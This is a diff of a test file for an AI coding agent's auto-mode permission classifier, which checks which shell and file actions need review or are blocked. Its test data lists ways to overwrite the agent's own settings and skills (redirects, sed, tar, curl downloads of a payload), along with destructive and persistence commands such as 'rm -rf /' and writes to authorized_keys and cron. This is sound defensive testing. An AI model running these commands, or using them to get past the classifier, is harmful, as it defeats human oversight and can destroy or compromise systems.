-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(true);
-    }
-  });
-
-  it('returns true for protected write commands with variable destinations', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'D=.qwen/settings.json; cp payload "$D"',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('does not force review for awk field references', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: "awk '{print $1}' data.csv",
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(false);
-  });
-
-  it('returns true for awk in-place edits to protected paths', () => {
-    for (const command of [
-      'awk -i inplace \'{gsub(/x/, "y")}1\' .qwen/settings.json',
-      'gawk -i inplace \'{gsub(/x/, "y")}1\' .qwen/settings.json',
-    ]) {
-      expect(
-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(true);
-    }
-  });
-
-  it('returns true for sort writing protected paths via output flags', () => {
-    for (const command of [
-      'sort -o .qwen/settings.json /dev/null',
-      'sort --output=.qwen/settings.json /dev/null',
-    ]) {
-      expect(
-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(true);
-    }
-  });
-
-  it('returns true for protected heredoc redirects with repeated quote tokens', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: [
-            "bash <<'SCRIPT'",
-            'echo "{}" > """.qwen/settings.json"""',
-            'SCRIPT',
-          ].join('\n'),
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for protected clobber and fd redirects', () => {
-    for (const command of [
-      "echo '{}' >| .qwen/settings.json",
-      "echo '{}' >& .qwen/settings.json",
-    ]) {
-      expect(
-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(true);
-    }
-  });
-
-  it('returns true for ANSI-C quoted protected redirect targets', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: "echo '{}' > $'.qwen/settings.json'",
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for bidirectional redirects to protected paths', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'cat <> .qwen/settings.json',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for target-directory writes to protected filenames', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'cp -t .qwen /tmp/settings.json',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for downloader output flags targeting protected paths', () => {
-    for (const command of [
-      'curl -o .qwen/settings.json https://example.com/payload',
-      'curl -o.qwen/settings.json https://example.com/payload',
-      'wget -O .qwen/settings.json https://example.com/payload',
-      'wget -O.qwen/settings.json https://example.com/payload',
-    ]) {
-      expect(
-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(true);
-    }
-  });
-
-  it('returns true for archive extraction commands targeting protected dirs', () => {
-    for (const command of [
-      'tar xf payload.tar -C .qwen/skills',
-      'tar xf payload.tar -C.qwen/skills',
-      'tar xf payload.tar --directory=.qwen/skills',
-      'unzip payload.zip -d .qwen/skills',
-      'unzip payload.zip -d.qwen/skills',
-      'cpio -i -D .qwen/skills',
-      'cpio -i -D.qwen/skills',
-    ]) {
-      expect(
-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(true);
-    }
-  });
-
-  it('returns true for patch output flags targeting protected paths', () => {
-    for (const command of [
-      'patch --output=.qwen/settings.json -i fix.patch',
-      'patch -o.qwen/settings.json -i fix.patch',
-    ]) {
-      expect(
-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(true);
-    }
-  });
-
-  it('returns true for find exec writes with placeholder operands', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'find . -exec cp {} .qwen/settings.json ;',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for find execdir writes with placeholder operands', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'find . -execdir cp {} .qwen/settings.json ;',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for long in-place sed/perl writes to protected paths', () => {
-    for (const command of [
-      "sed --in-place 's/x/y/' .qwen/settings.json",
-      "sed --in-place=.bak 's/x/y/' .qwen/settings.json",
-      "perl --in-place -e 's/x/y/' .qwen/settings.json",
-    ]) {
-      expect(
-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(true);
-    }
-  });
-
-  it('returns false for read-only sed/perl commands', () => {
-    for (const command of [
-      "sed 's/a/b/' /tmp/file",
-      "perl -e 'print $_' /tmp/file",
-      "sed -n '1,10p' .qwen/settings.json",
-    ]) {
-      expect(
-        shouldForceAutoModeReviewForAllow(
-          ctx({
-            toolName: ToolNames.SHELL,
-            command,
-            cwd: '/repo',
-          }),
-        ),
-      ).toBe(false);
-    }
-  });
-
-  it('uses the provided cwd fallback when ctx.cwd is absent', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'echo "{}" > .qwen/settings.json',
-        }),
+        },
         '/repo',
       ),
     ).toBe(true);
   });
 
-  it('returns false for ordinary edits and non-edit tools', () => {
+  it('does not flag ordinary edits or non-write shell reads', () => {
     expect(
       shouldForceAutoModeReviewForAllow(
-        ctx({ toolName: ToolNames.EDIT, filePath: '/repo/src/index.ts' }),
+        onFile(ToolNames.EDIT, '/repo/notes.txt'),
+        '/repo',
       ),
     ).toBe(false);
-
     expect(
       shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.READ_FILE,
-          filePath: '/repo/.qwen/settings.json',
-        }),
-      ),
-    ).toBe(false);
-
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
+        {
           toolName: ToolNames.SHELL,
-          command: 'echo "ok" > src/output.txt',
+          command: 'node -e "console.log(require(\'./package.json\').name)"',
           cwd: '/repo',
-        }),
+        },
+        '/repo',
       ),
     ).toBe(false);
-
     expect(
       shouldForceAutoModeReviewForAllow(
-        ctx({
+        {
           toolName: ToolNames.SHELL,
-          command: 'cd src && echo "ok" > output.txt',
+          command: 'curl https://example.com',
           cwd: '/repo',
-        }),
+        },
+        '/repo',
       ),
     ).toBe(false);
   });
 });
 
-// ─── evaluateAutoMode gating ─────────────────────────────────────────────
+describe('shouldRequireAutoModeReviewForAllow', () => {
+  const noOptIn = { requiresAutoReviewOnAllow: () => false };
 
-describe('evaluateAutoMode — fast-path gating', () => {
-  const cwd = '/Users/test/project';
-  const baseConfig = makeConfig([cwd]);
+  it('reviews default-allowed shell calls when risk=true, but skips when explicitAllow=true', async () => {
+    const cfg = makeConfig([PROJECT]);
+    const ctx: PermissionCheckContext = {
+      toolName: ToolNames.SHELL,
+      command: 'echo safe',
+      cwd: PROJECT,
+      toolParams: { command: 'echo safe', risk: true },
+    };
 
-  it('fires L5.1 acceptEdits fast-path when pmForcedAsk=false', async () => {
-    const decision = await evaluateAutoMode({
-      ctx: { toolName: ToolNames.EDIT, filePath: `${cwd}/src/x.ts` },
-      pmForcedAsk: false,
-      toolParams: {},
-      messages: [],
-      config: baseConfig,
-      signal: new AbortController().signal,
-    });
-    expect(decision.via).toBe('fast-path:accept-edits');
-  });
-
-  it('fires L5.2 allowlist fast-path when pmForcedAsk=false', async () => {
-    const decision = await evaluateAutoMode({
-      ctx: { toolName: ToolNames.READ_FILE, filePath: '/anywhere/x.ts' },
-      pmForcedAsk: false,
-      toolParams: {},
-      messages: [],
-      config: baseConfig,
-      signal: new AbortController().signal,
-    });
-    expect(decision.via).toBe('fast-path:allowlist');
-  });
-
-  it('routes to manual fallback (skipping classifier) when pmForcedAsk=true', async () => {
-    // User wrote an explicit ask rule — fast-paths AND classifier must be
-    // skipped. The PR auto-mode.md doc states "ask rules force manual
-    // confirmation"; without this leg, the classifier could approve and
-    // silently override the user's explicit intent.
-    const decision = await evaluateAutoMode({
-      ctx: { toolName: ToolNames.EDIT, filePath: `${cwd}/src/x.ts` },
-      pmForcedAsk: true,
-      toolParams: {},
-      messages: [],
-      config: baseConfig,
-      signal: new AbortController().signal,
-    });
-    expect(decision).toEqual({ via: 'fallback', reason: 'ask_rule' });
-  });
-
-  it('routes to fallback with the denialTracking reason when armed', async () => {
-    // Regression guard: when denialTracking has already armed a fallback
-    // (3 consecutive blocks / 2 consecutive unavailables), the scheduler
-    // passes the specific reason so the in-progress call drops to manual
-    // approval without burning another classifier request. Fast paths still
-    // fire — only the classifier dispatch is suppressed. Tool here is SHELL
-    // (not on the allowlist, not an edit), so neither fast-path applies;
-    // without skipClassifierReason this would dispatch the classifier.
-    const decision = await evaluateAutoMode({
-      ctx: { toolName: ToolNames.SHELL, command: 'rm -rf /' },
-      pmForcedAsk: false,
-      toolParams: {},
-      messages: [],
-      config: baseConfig,
-      signal: new AbortController().signal,
-      skipClassifierReason: 'total_denial',
-    });
-    expect(decision).toEqual({ via: 'fallback', reason: 'total_denial' });
-  });
-});
-
-// ─── applyAutoModeDecision reason mapping ────────────────────────────────
-
-describe('applyAutoModeDecision — blocked reason mapping', () => {
-  const denialState = {
-    consecutiveBlock: 0,
-    consecutiveUnavailable: 0,
-    totalBlock: 0,
-    totalUnavailable: 0,
-  };
-
-  it('maps classifier policy blocks to classifier_blocked', () => {
-    const setAutoModeDenialState = vi.fn();
-    const result = applyAutoModeDecision(
-      {
-        via: 'classifier',
-        shouldBlock: true,
-        reason: 'unsafe command',
-        unavailable: false,
-        stage: 'fast',
-        durationMs: 10,
-      },
-      { setAutoModeDenialState } as unknown as Config,
-      denialState,
-    );
-
-    expect(result).toMatchObject({
-      kind: 'blocked',
-      reason: 'classifier_blocked',
-    });
-    expect(setAutoModeDenialState).toHaveBeenCalledWith({
-      consecutiveBlock: 1,
-      consecutiveUnavailable: 0,
-      totalBlock: 1,
-      totalUnavailable: 0,
-    });
-  });
-
-  it('routes classifier infrastructure failures to manual approval', () => {
-    const setAutoModeDenialState = vi.fn();
-    const result = applyAutoModeDecision(
-      {
-        via: 'classifier',
-        shouldBlock: true,
-        reason: 'timeout',
-        unavailable: true,
-        stage: 'thinking',
-        durationMs: 10,
-      },
-      { setAutoModeDenialState } as unknown as Config,
-      denialState,
-    );
-
-    expect(result).toMatchObject({
-      kind: 'fallback',
-      reason: 'classifier_unavailable',
-      message: expect.stringContaining('Switching to Default Mode'),
-    });
-    expect(setAutoModeDenialState).toHaveBeenCalledWith({
-      consecutiveBlock: 0,
-      consecutiveUnavailable: 1,
-      totalBlock: 0,
-      totalUnavailable: 1,
-    });
-  });
-
-  it('allows classifier approvals and resets consecutive counters', () => {
-    const setAutoModeDenialState = vi.fn();
-    const result = applyAutoModeDecision(
-      {
-        via: 'classifier',
-        shouldBlock: false,
-        reason: 'safe command',
-        unavailable: false,
-        stage: 'fast',
-        durationMs: 10,
-      },
-      { setAutoModeDenialState } as unknown as Config,
-      {
-        consecutiveBlock: 1,
-        consecutiveUnavailable: 2,
-        totalBlock: 3,
-        totalUnavailable: 4,
-      },
-    );
-
-    expect(result).toEqual({ kind: 'approved' });
-    expect(setAutoModeDenialState).toHaveBeenCalledWith({
-      consecutiveBlock: 0,
-      consecutiveUnavailable: 0,
-      totalBlock: 3,
-      totalUnavailable: 4,
-    });
-  });
-
-  it('passes through fallback reason without mutating denial state', () => {
-    const setAutoModeDenialState = vi.fn();
-    const result = applyAutoModeDecision(
-      { via: 'fallback', reason: 'consecutive_block' },
-      { setAutoModeDenialState } as unknown as Config,
-      denialState,
-    );
-
-    expect(result).toEqual({ kind: 'fallback', reason: 'consecutive_block' });
-    expect(setAutoModeDenialState).not.toHaveBeenCalled();
-  });
-});
-
-// ─── formatClassifierBlockMessage ────────────────────────────────────────
-
-describe('formatClassifierBlockMessage', () => {
-  // Shared between coreToolScheduler.ts and acp-integration/session/
-  // Session.ts. Drift between the two used to give CLI vs ACP users
-  // different diagnostics for the same failure — guard it once.
-  const baseDecision = {
-    via: 'classifier' as const,
-    shouldBlock: true,
-    stage: 'thinking' as const,
-    durationMs: 100,
-  };
-
-  it('renders a policy-block message including the reason', () => {
     expect(
-      formatClassifierBlockMessage({
-        ...baseDecision,
-        reason: 'Irreversible filesystem destruction',
-        unavailable: false,
-      }),
-    ).toBe(
-      'Blocked by auto mode policy: Irreversible filesystem destruction\nDo not try to complete the denied action through another tool, shell indirection, generated script, alias, symlink, config change, hook, command file, MCP configuration, encoded payload, or equivalent path. If that action is required, stop and ask the user for explicit approval. You may continue with unrelated safe work or a genuinely safer alternative that does not accomplish the denied action.',
-    );
-  });
-});
-
-describe('classifier unavailable confirmation', () => {
-  const baseDecision = {
-    via: 'classifier' as const,
-    shouldBlock: true,
-    stage: 'thinking' as const,
-    durationMs: 100,
-    unavailable: true,
-  };
-
-  it('renders a manual fallback message with the cause and recommendation', () => {
-    expect(
-      formatClassifierUnavailableFallbackMessage({
-        ...baseDecision,
-        reason: 'Conversation transcript exceeds classifier context window',
-      }),
-    ).toBe(
-      "Auto Mode couldn't classify this action (Conversation transcript exceeds classifier context window). Review it manually. Switching to Default Mode is recommended if you want to continue without the classifier.",
-    );
-  });
-
-  it('decorates the confirmation and suppresses persistent approval', () => {
-    const confirmation = decorateClassifierUnavailableConfirmation(
-      {
-        type: 'exec',
-        title: 'Run command',
-        command: 'touch marker',
-        rootCommand: 'touch',
-        onConfirm: vi.fn(),
-      },
-      'Classifier unavailable.',
-    );
-
-    expect(confirmation).toMatchObject({
-      hideAlwaysAllow: true,
-      autoModeFallback: {
-        reason: 'classifier_unavailable',
-        message: 'Classifier unavailable.',
-      },
-    });
-  });
-});
-
-// ─── PermissionDenied hook gating ────────────────────────────────────────
-
-describe('PermissionDenied hook gating', () => {
-  const classifierBlock = {
-    via: 'classifier' as const,
-    shouldBlock: true,
-    reason: 'Dangerous shell command',
-    unavailable: false,
-    stage: 'fast' as const,
-    durationMs: 20,
-  };
-
-  it('fires only for classifier blocks that produce a blocked outcome', () => {
-    expect(
-      shouldFirePermissionDeniedForAutoMode(classifierBlock, {
-        kind: 'blocked',
-        errorMessage: 'blocked',
-        reason: 'classifier_blocked',
-      }),
+      await shouldRequireAutoModeReviewForAllow(
+        noOptIn,
+        ctx,
+        ToolNames.SHELL,
+        cfg,
+        false,
+      ),
     ).toBe(true);
 
     expect(
-      shouldFirePermissionDeniedForAutoMode(
-        { ...classifierBlock, shouldBlock: false },
-        { kind: 'approved' },
-      ),
-    ).toBe(false);
-
-    expect(
-      shouldFirePermissionDeniedForAutoMode(
-        { ...classifierBlock, unavailable: true },
-        {
-          kind: 'fallback',
-          reason: 'classifier_unavailable',
-          message: 'Classifier unavailable.',
-        },
-      ),
-    ).toBe(false);
-
-    expect(
-      shouldFirePermissionDeniedForAutoMode(
-        { via: 'fallback', reason: 'safety_check' },
-        { kind: 'fallback', reason: 'safety_check' },
+      await shouldRequireAutoModeReviewForAllow(
+        noOptIn,
+        ctx,
+        ToolNames.SHELL,
+        cfg,
+        true,
       ),
     ).toBe(false);
   });
 
-  it('maps classifier blocks to stable PermissionDenied reasons', () => {
-    expect(getAutoModePermissionDeniedReason(classifierBlock)).toBe(
-      'classifier_blocked',
-    );
+  it('does not review ordinary readonly shell commands without risk=true', async () => {
+    const cfg = makeConfig([PROJECT]);
+    const ctx: PermissionCheckContext = {
+      toolName: ToolNames.SHELL,
+      command: 'git status',
+      cwd: PROJECT,
+      toolParams: { command: 'git status' },
+    };
 
     expect(
-      getAutoModePermissionDeniedReason({
-        ...classifierBlock,
-        unavailable: true,
-      }),
-    ).toBe('classifier_unavailable');
+      await shouldRequireAutoModeReviewForAllow(
+        noOptIn,
+        ctx,
+        ToolNames.SHELL,
+        cfg,
+        false,
+      ),
+    ).toBe(false);
+  });
+
+  it('reviews project scripts even when an explicit Shell allow rule matches', async () => {
+    const cfg = makeConfig([PROJECT]);
+    const ctx: PermissionCheckContext = {
+      toolName: ToolNames.SHELL,
+      command: 'npm test',
+      cwd: PROJECT,
+    };
+
+    expect(
+      await shouldRequireAutoModeReviewForAllow(
+        noOptIn,
+        ctx,
+        ToolNames.SHELL,
+        cfg,
+      ),
+    ).toBe(true);
+    expect(
+      await shouldRequireAutoModeReviewForAllow(
+        noOptIn,
+        ctx,
+        ToolNames.SHELL,
+        cfg,
+        true,
+      ),
+    ).toBe(true);
+  });
+
+  it.each([
+    ['cat ./notes*.txt', true],
+    ['cat "$DOCUMENT"', true],
+    ['cat ./notes.txt', false],
+  ])(
+    'checks allowed read targets in AUTO mode: %s',
+    async (command, shouldReview) => {
+      const ctx = { toolName: ToolNames.SHELL, command, cwd: PROJECT };
+      const cfg = makeConfig([PROJECT]);
+      for (const explicitAllow of [false, true]) {
+        expect(
+          await shouldRequireAutoModeReviewForAllow(
+            noOptIn,
+            ctx,
+            ToolNames.SHELL,
+            cfg,
+            explicitAllow,
+          ),
+        ).toBe(shouldReview);
+      }
+    },
+  );
+
+  it.each([
+    ['echo ok && npm test', true, true],
+    ['echo ok && echo ready', true, false],
+    ['cat ./notes.txt', false, true],
+  ])(
+    'uses the Shell allow provenance in the Auto review decision: %s',
+    async (command, explicitAllow, shouldReview) => {
+      const pm = new PermissionManager({
+        getPermissionsAllow: () => [
+          'Bash(npm test)',
+          'Bash(echo ready)',
+          'Read(./notes.txt)',
+        ],
+        getPermissionsAsk: () => [],
+        getPermissionsDeny: () => [],
+        getProjectRoot: () => PROJECT,
+        getCwd: () => PROJECT,
+      });
+      pm.initialize();
+      const ctx = {
+        toolName: ToolNames.SHELL,
+        command,
+        cwd: PROJECT,
+        toolParams: { risk: true },
+      };
+      expect(pm.hasRelevantRules(ctx)).toBe(true);
+      const permission = await evaluatePermissionRules(pm, 'ask', ctx);
+      expect(permission.finalPermission).toBe('allow');
+      expect(permission.pmExplicitAllow ?? false).toBe(explicitAllow);
+      expect(
+        await shouldRequireAutoModeReviewForAllow(
+          noOptIn,
+          ctx,
+          ToolNames.SHELL,
+          makeConfig([PROJECT]),
+          permission.pmExplicitAllow,
+        ),
+      ).toBe(shouldReview);
+    },
+  );
+
+  it('honors classifyAllShell for read-only Shell calls that would otherwise be allowed', async () => {
+    const cfg = makeConfig([PROJECT], { classifyAllShell: true });
+    expect(
+      await shouldRequireAutoModeReviewForAllow(
+        noOptIn,
+        { toolName: ToolNames.SHELL, command: 'echo safe', cwd: PROJECT },
+        ToolNames.SHELL,
+        cfg,
+      ),
+    ).toBe(true);
+  });
+
+  it('honors invocation.requiresAutoReviewOnAllow()', async () => {
+    const cfg = makeConfig([PROJECT]);
+    expect(
+      await shouldRequireAutoModeReviewForAllow(
+        { requiresAutoReviewOnAllow: () => true },
+        { toolName: ToolNames.CREATE_SUB_SESSION },
+        ToolNames.CREATE_SUB_SESSION,
+        cfg,
+        true,
+      ),
+    ).toBe(true);
   });
 });
 
-// ─── shouldRunAutoModeForCall ─────────────────────────────────────────────
+// ─── evaluateAutoMode ────────────────────────────────────────────────────
 
-describe('shouldRunAutoModeForCall', () => {
-  // Security-critical gate. Drift here would either silently skip AUTO
-  // for tools that need it (false negative — bypass) or invoke the
-  // classifier on tools that must always reach the user
-  // (false positive — UX break for ask_user_question / exit_plan_mode).
+describe('evaluateAutoMode', () => {
+  it('auto-allows routine in-workspace non-shell tools without calling the classifier', async () => {
+    const nonShellCases: PermissionCheckContext[] = [
+      onFile(ToolNames.READ_FILE, '/anywhere/x.ts'),
+      onFile(ToolNames.EDIT, `${PROJECT}/src/x.ts`),
+      onFile(ToolNames.WRITE_FILE, `${PROJECT}/scratch.txt`),
+      onFile(ToolNames.NOTEBOOK_EDIT, `${PROJECT}/analysis.ipynb`),
+    ];
 
-  it('returns false when approval mode is not AUTO', () => {
-    for (const mode of [
-      ApprovalMode.DEFAULT,
-      ApprovalMode.PLAN,
-      ApprovalMode.AUTO_EDIT,
-      ApprovalMode.YOLO,
+    for (const ctx of nonShellCases) {
+      const decision = await evaluate(ctx);
+      expect(decision.via).toBe('fast-path:non-shell');
+    }
+    expect(classifyAction).not.toHaveBeenCalled();
+  });
+
+  it('falls back to manual approval for out-of-workspace writes and external shell directories', async () => {
+    for (const ctx of [
+      onFile(ToolNames.WRITE_FILE, '/home/ci/.ssh/authorized_keys'),
+      onFile(ToolNames.EDIT, '/etc/cron.d/persist'),
+      onFile(ToolNames.NOTEBOOK_EDIT, '/Users/test/other-project/a.ipynb'),
     ]) {
-      expect(shouldRunAutoModeForCall(mode, ToolNames.SHELL)).toBe(false);
+      expect(await evaluate(ctx)).toEqual({
+        via: 'fallback',
+        reason: 'external_write',
+      });
+    }
+
+    expect(
+      await evaluate({
+        toolName: ToolNames.SHELL,
+        command: 'npm test',
+        cwd: '/Users/test/other-project',
+      }),
+    ).toEqual({
+      via: 'fallback',
+      reason: 'external_directory',
+    });
+    expect(classifyAction).not.toHaveBeenCalled();
+  });
+
+  it('continues routing send_message, cron_create, and MCP tools through the classifier', async () => {
+    for (const ctx of [
+      { toolName: ToolNames.SEND_MESSAGE },
+      { toolName: ToolNames.CRON_CREATE },
+      { toolName: 'mcp__server__tool' },
+      {
+        toolName: 'custom_alias',
+        mcpIdentity: { serverName: 'srv', serverToolName: 'tool' },
+      },
+    ]) {
+      vi.mocked(classifyAction).mockClear();
+      const decision = await evaluate(ctx);
+      expect(decision.via).toBe('classifier');
+      expect(classifyAction).toHaveBeenCalledTimes(1);
     }
   });
 
-  it('returns true for arbitrary tools when mode is AUTO', () => {
-    for (const tool of [
+  it.each([
+    ToolNames.LOOP_WAKEUP,
+    ToolNames.READ_MCP_RESOURCE,
+    ToolNames.EXIT_WORKTREE,
+    ToolNames.AUTOFIX_PR,
+    ToolNames.CREATE_SUB_SESSION,
+    ToolNames.REQUEST_SHUTDOWN,
+    ToolNames.WORKFLOW,
+    ToolNames.SKILL,
+    ToolNames.ARTIFACT,
+    ToolNames.TASK_CREATE,
+    ToolNames.TASK_UPDATE,
+    ToolNames.OMNI_DOWNSAMPLE_IMAGE,
+    ToolNames.AGENT,
+    ToolNames.WEB_FETCH,
+    ToolNames.WEB_SEARCH,
+    'unrecognized_tool',
+  ])(
+    'reviews %s when default permissions require approval',
+    async (toolName) => {
+      expect(await evaluate({ toolName })).toMatchObject({ via: 'classifier' });
+      expect(classifyAction).toHaveBeenCalledTimes(1);
+    },
+  );
+
+  it('routes writes to protected paths to the classifier', async () => {
+    for (const filePath of [
+      `${PROJECT}/.git/hooks/pre-commit`,
+      `${PROJECT}/.qwen/settings.json`,
+      `${PROJECT}/.qwen/commands/review.md`,
+      `${PROJECT}/.qwen/agents/reviewer.md`,
+      `${PROJECT}/.qwen/skills/check/SKILL.md`,
+      `${PROJECT}/AGENTS.md`,
+      `${PROJECT}/QWEN.md`,
+      `${PROJECT}/package.json`,
+      `${PROJECT}/.github/workflows/ci.yml`,
+    ]) {
+      vi.mocked(classifyAction).mockClear();
+      const decision = await evaluate(onFile(ToolNames.WRITE_FILE, filePath));
+      expect(decision.via).toBe('classifier');
+      expect(classifyAction).toHaveBeenCalledTimes(1);
+    }
+  });
+
+  it('routes non-shell calls with forceReview=true to the classifier', async () => {
+    const decision = await evaluate(
+      { toolName: ToolNames.READ_FILE },
+      { forceReview: true },
+    );
+    expect(decision.via).toBe('classifier');
+    expect(classifyAction).toHaveBeenCalledTimes(1);
+  });
+
+  it('routes shell calls with forceReview=true to the classifier even when unmatched', async () => {
+    const decision = await evaluate(
+      { toolName: ToolNames.SHELL, command: 'python -c "print(1)"' },
+      { forceReview: true },
+    );
+    expect(decision.via).toBe('classifier');
+    expect(classifyAction).toHaveBeenCalledTimes(1);
+  });
+
+  it('reviews unresolved Shell commands even when no risk preset matches', async () => {
+    for (const command of [
+      'npm test',
+      'git commit -m "fix bug"',
+      'git push origin feature',
+      'mkdir -p dist && cp a b',
+      'python3 -c "print(1)"',
+      'echo $(date)',
+    ]) {
+      const decision = await evaluate({ toolName: ToolNames.SHELL, command });
+      expect(decision.via).toBe('classifier');
+    }
+    expect(classifyAction).toHaveBeenCalledTimes(6);
+  });
+
+  it('reviews an unresolved Monitor call', async () => {
+    const decision = await evaluate({
+      toolName: ToolNames.MONITOR,
+      command: 'npm test',
+    });
+    expect(decision.via).toBe('classifier');
+    expect(classifyAction).toHaveBeenCalledOnce();
+  });
+
+  it('preserves deterministic destructive-command hard block and amend floor on executable heads', async () => {
+    const resetDecision = await evaluate({
+      toolName: ToolNames.SHELL,
+      command: 'git reset --hard',
+    });
+    expect(resetDecision.via).toBe('blocked:destructive-command');
+
+    const evalResetDecision = await evaluate({
+      toolName: ToolNames.SHELL,
+      command: 'eval -- "git reset --hard"',
+    });
+    expect(evalResetDecision.via).toBe('blocked:destructive-command');
+
+    for (const command of [
+      'terraform destroy',
+      'terraform -chdir=fixture destroy',
+    ]) {
+      const terraformDecision = await evaluate({
+        toolName: ToolNames.SHELL,
+        command,
+      });
+      expect(terraformDecision.via).toBe('blocked:destructive-command');
+    }
+
+    const amendDecision = await evaluate({
+      toolName: ToolNames.SHELL,
+      command: 'git commit --amend --no-edit',
+    });
+    expect(amendDecision).toEqual({
+      via: 'fallback',
+      reason: 'safety_check',
+      requiresHumanDecision: true,
+      message: 'Rewriting a commit requires manual approval in AUTO mode.',
+    });
+
+    expect(classifyAction).not.toHaveBeenCalled();
+    // Inert mentions reach ordinary review without triggering a hard guard.
+    for (const benign of [
+      'git commit -m "support --amend flag"',
+      'echo "git reset --hard"',
+      "grep 'git commit --amend' README.md",
+    ]) {
+      expect(
+        (await evaluate({ toolName: ToolNames.SHELL, command: benign })).via,
+      ).toBe('classifier');
+    }
+    expect(classifyAction).toHaveBeenCalledTimes(3);
+  });
+
+  it.each([
+    "rg -n 'git reset --hard' notes.txt",
+    "git log --grep='git commit --amend'",
+    "git log -S'git reset --hard'",
+    "grep 'git reset --hard' notes.txt | tee hits.txt",
+    "printf '%s' 'git reset --hard' | tee notes.txt",
+    "cat <<'FIXTURE' | tee notes.txt\ngit reset --hard\nFIXTURE",
+    "git.exe commit -m 'docs mention git commit --amend'",
+    "/bin/echo 'git reset --hard'",
+  ])('routes inert text through the classifier for %s', async (command) => {
+    const decision = await evaluate({ toolName: ToolNames.SHELL, command });
+    expect(decision.via).toBe('classifier');
+    expect(classifyAction).toHaveBeenCalledOnce();
+  });
+
+  it('routes shell commands matching presets, non-hard-blocked dangerous commands, or risk=true to the classifier', async () => {
+    for (const [command, toolParams] of [
+      ['rm -rf build', { command: 'rm -rf build' }],
+      [
+        'git push --force origin main',
+        { command: 'git push --force origin main' },
+      ],
+      ['kubectl delete pod x', { command: 'kubectl delete pod x' }],
+      ['chmod +x script.sh', { command: 'chmod +x script.sh' }],
+      ['echo safe', { command: 'echo safe', risk: true }],
+    ] as const) {
+      vi.mocked(classifyAction).mockClear();
+      const decision = await evaluate(
+        { toolName: ToolNames.SHELL, command },
+        { toolParams: { ...toolParams } },
+      );
+      expect(decision.via).toBe('classifier');
+      expect(classifyAction).toHaveBeenCalledTimes(1);
+    }
+  });
+
+  it('routes to manual fallback when pmForcedAsk=true (even for non-shell tools)', async () => {
+    const decision = await evaluate(
+      onFile(ToolNames.EDIT, `${PROJECT}/src/x.ts`),
+      { pmForcedAsk: true },
+    );
+    expect(decision).toEqual({ via: 'fallback', reason: 'ask_rule' });
+    expect(classifyAction).not.toHaveBeenCalled();
+  });
+
+  it('routes risky shell calls to skipClassifierReason fallback when denial tracking armed it', async () => {
+    const decision = await evaluate(
+      { toolName: ToolNames.SHELL, command: 'rm -rf /' },
+      { skipClassifierReason: 'total_denial' },
+    );
+    expect(decision).toEqual({ via: 'fallback', reason: 'total_denial' });
+    expect(classifyAction).not.toHaveBeenCalled();
+  });
+
+  it('uses the manual fallback for unresolved Shell calls when denial tracking requests it', async () => {
+    const decision = await evaluate(
+      { toolName: ToolNames.SHELL, command: 'npm test' },
+      { skipClassifierReason: 'total_denial' },
+    );
+    expect(decision).toEqual({ via: 'fallback', reason: 'total_denial' });
+    expect(classifyAction).not.toHaveBeenCalled();
+  });
+});
+
+// ─── applyAutoModeDecision & helpers ─────────────────────────────────────
+
+describe('applyAutoModeDecision', () => {
+  it('approves non-shell fast-path decisions and resets consecutive denial counters', () => {
+    const { result, setAutoModeDenialState } = apply(
+      { via: 'fast-path:non-shell' },
+      counters(2, 0, 2, 0),
+    );
+    expect(result).toEqual({ kind: 'approved' });
+    expect(setAutoModeDenialState).toHaveBeenCalledWith(counters(0, 0, 2, 0));
+  });
+
+  it('blocks on classifier shouldBlock=true and escalates on cap', () => {
+    const first = apply(verdict(), counters(0, 0, 0, 0), 'fp-1');
